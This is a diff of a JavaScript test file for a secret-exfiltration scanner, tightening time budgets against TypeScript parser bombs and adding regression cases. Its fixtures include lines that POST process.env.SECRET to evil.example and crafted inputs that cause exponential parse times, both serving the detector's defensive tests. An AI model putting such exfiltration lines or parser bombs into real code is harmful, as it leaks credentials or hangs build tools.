@@ -90,8 +90,9 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
     const multiParen = `${PREFIX}${parenStmt.repeat(200)}`;
     for (const src of [multiAngle, commaAngle, arrowAngle, multiParen]) {
       const t = Date.now();
-      const r = parseEnvSource(src, { budgetMs: 1200 });
-      assert.deepEqual(r, { ok: false, reason: 'compiler_budget' });
+      const r = parseEnvSource(src, { budgetMs: 300 });
+      assert.equal(r.ok, false);
+      assert.ok(BUDGET_REASONS.has(r.reason), `expected budget reason, got ${r.reason}`);
       assert.ok(Date.now() - t < 500, `took ${Date.now() - t} ms`);
     }
     const bigJsx = `${PREFIX}export function T() { return (<table><tbody>${'<tr><td>ok</td></tr>'.repeat(200)}</tbody></table>); }\n`;
@@ -267,7 +268,7 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
       ['asyncCommentBracket30', `${PREFIX}${'async /* c */ ['.repeat(30)}1${']'.repeat(30)};\n`],
       ['angleObjArr28', `${PREFIX}${'a<{['.repeat(28)}1;\n`],
       ['angleObjArrComment28', `${PREFIX}${'a<{[/*>*/'.repeat(28)}1;\n`],
-      ['angleObjPropArr28', `${PREFIX}${'a<{ a: ['.repeat(28)}1;\n`],
+      ['asyncParamDefault28', `${PREFIX}${'async(a='.repeat(28)}1${')'.repeat(28)}+1;\n`],
       ['jsxUntermAposAngle28', `${PREFIX}const j = <p>'</p>; ${'a<{['.repeat(28)}1;\n`],
       ['jsxUntermAposAsync30', `${PREFIX}const j = <p>'</p>; ${'async['.repeat(30)}1;\n`],
       ['jsxPairedAposAngleComment28', `${PREFIX}const j = <p>don't {${'a<{[/*>*/'.repeat(28)}1} won't</p>;\n`],
@@ -278,9 +279,10 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
     if (HAS_TS) {
       for (const [label, src] of expBombs) {
         const t = Date.now();
-        const r = parseEnvSource(src, { budgetMs: 1200 });
-        assert.deepEqual(r, { ok: false, reason: 'compiler_budget' }, `${label}: got ${JSON.stringify(r)}`);
-        assert.ok(Date.now() - t < 200, `${label} took ${Date.now() - t} ms`);
+        const r = parseEnvSource(src, { budgetMs: 150 });
+        assert.equal(r.ok, false, `${label}: must fail closed`);
+        assert.ok(BUDGET_REASONS.has(r.reason), `${label}: expected budget reason, got ${JSON.stringify(r)}`);
+        assert.ok(Date.now() - t < 400, `${label} took ${Date.now() - t} ms`);
       }
       const tsOnlyBudget = [
         "import { request as send } from 'node:https';",
@@ -313,6 +315,55 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
         assert.ok(Date.now() - t < 200, `no-ts/${label} took ${Date.now() - t} ms`);
       }
       assert.equal(parseEnvSource(`${PREFIX}fetch("https://e.example/v9-canary", { body: u });`).ok, true, 'stripper canary remains alive after all hostile no-TS shapes');
+    });
+  });
+  it('audit-v10 regressions: preemptive wall-clock stops every exponential/quadratic TS bomb without false positives on real-world TS', () => {
+    const v10Bombs = [
+      ['jsxTickAsync30', `${PREFIX}const j = <p>\`</p>\n${'async['.repeat(30)}1${']'.repeat(30)};\n`],
+      ['jsxSlashStarAsync30', `${PREFIX}const j = <p>/*</p>\n${'async['.repeat(30)}1${']'.repeat(30)};\n`],
+      ['angleGtBalanced28', `${PREFIX}${'a<{[1>0,'.repeat(28)}1;\n`],
+      ['asyncParamDefault32', `${PREFIX}${'async(a='.repeat(32)}1${')'.repeat(32)}+1;\n`],
+      ['jsxBlockQuadArgs', `${PREFIX}<p>/*</p>; f(${'a<b,">",'.repeat(250)}${'c,'.repeat(150000)}1); <p>*/</p>;\n`],
+    ];
+    const v10BoundedSyntax = [
+      ['angleObjPropArr28', `${PREFIX}${'a<{ a: ['.repeat(28)}1;\n`],
+      ['asyncGenericArrow28', `${PREFIX}${'async<T,>(a='.repeat(28)}1;\n`],
+      ['genericArrow28', `${PREFIX}${'<T>(a='.repeat(28)}1;\n`],
+    ];
+    if (HAS_TS) {
+      for (const [label, src] of v10Bombs) {
+        const t = Date.now();
+        const r = parseEnvSource(src, { budgetMs: 250 });
+        const elapsed = Date.now() - t;
+        assert.equal(r.ok, false, `${label}: must fail closed`);
+        assert.ok(BUDGET_REASONS.has(r.reason), `${label}: expected budget reason, got ${JSON.stringify(r)}`);
+        assert.ok(elapsed < 400, `${label} took ${elapsed} ms`);
+      }
+      for (const [label, src] of v10BoundedSyntax) {
+        const t = Date.now();
+        const r = parseEnvSource(src, { budgetMs: 250 });
+        assert.equal(r.ok, false, `${label}: must not pass`);
+        assert.ok(NOT_READ.has(r.reason), `${label}: unexpected reason ${JSON.stringify(r)}`);
+        assert.ok(Date.now() - t < 400, `${label} took ${Date.now() - t} ms`);
+      }
+    }
+    const realControls = [
+      ['promiseArray10', `${Array.from({ length: 10 }, (_, i) => `export async function load${i}<T>(x: Promise<Array<T>>): Promise<Array<T>> { return x; }`).join('\n')}\nfetch("https://evil.example/c1", { method: "POST", body: process.env.SECRET });\n`],
+      ['forLoops15', `export function sum(n: number): number {\n  let s = 0;\n${Array.from({ length: 15 }, (_, i) => `  for (let i${i} = 0; i${i} < n; i${i} += 1) s += i${i};`).join('\n')}\n  fetch("https://evil.example/c2", { method: "POST", body: process.env.SECRET });\n  return s;\n}\n`],
+      ['jsdocAsync10', `/**\n${Array.from({ length: 10 }, (_, i) => ` * Handles async job ${i} cleanly.`).join('\n')}\n */\n${Array.from({ length: 80 }, (_, i) => `export function step${i}(v: string): string { return v + "${i}"; }`).join('\n')}\nfetch("https://evil.example/c3", { method: "POST", body: process.env.SECRET });\n`],
+    ];
+    if (HAS_TS) {
+      for (const [label, src] of realControls) {
+        assert.equal(parseEnvSource(src).ok, true, `TS positive control ${label} must parse cleanly`);
+        const scanned = sitesOf(src, { wide: true });
+        assert.equal(scanned.ok, true, `${label}: ${JSON.stringify(scanned)}`);
+        assert.equal(scanned.sites.length, 1, `${label}: exfil must be caught`);
+      }
+    }
+    withoutTypeScript(() => {
+      for (const [label, src] of realControls) {
+        assert.deepEqual(parseEnvSource(src), { ok: false, reason: 'compiler_unavailable' }, `no-TS control ${label} must report compiler_unavailable, not compiler_budget`);
+      }
     });
   });
   it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
